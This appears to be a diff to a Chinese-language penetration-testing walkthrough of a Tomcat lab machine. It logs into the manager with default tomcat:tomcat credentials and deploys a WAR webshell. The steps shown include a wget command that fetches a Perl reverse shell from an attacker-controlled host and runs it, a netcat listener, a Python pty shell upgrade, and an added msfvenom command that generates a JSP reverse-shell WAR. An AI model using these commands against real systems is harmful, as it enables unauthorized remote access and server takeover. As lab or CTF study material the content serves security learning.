@@ -2,6 +2,9 @@
 
 以默认密码tomcat：tomcat进入 Tomcat Web Application Manager ，发现可以上传war文件并部署
 
+
+-----------------------------------------
+
 ### 写index.jsp
 
 ```jsp
@@ -47,9 +50,20 @@ http://192.168.56.101:8080/webshell/index.jsp 就是我们的shell页面
 - wget -O /tmp/shell.pl http://192.168.56.1:8000/pl.pl
 - perl /tmp/shell.pl
 - 正在用nc监听的本机会得到一个命令提示符
-- python -c ‘import pty; pty.spawn(“/bin/sh”)’
+- python -c ”import pty; pty.spawn(’/bin/bash‘)“
+
+---------------------------------------------
+
+### msfvenom
+
+以上这么多可以用msfvenom简化
+
+- `msfvenom -p java/jsp_shell_reverse_tcp LHOST=192.168.239.129 LPORT=12345 -f war > r_jsp_shell_12345.war`
+- python -c ”import pty; pty.spawn(’/bin/bash‘)“
 
 
+
+----------------------------------------------
 
 # Reverse Shell Cheat Sheet
 
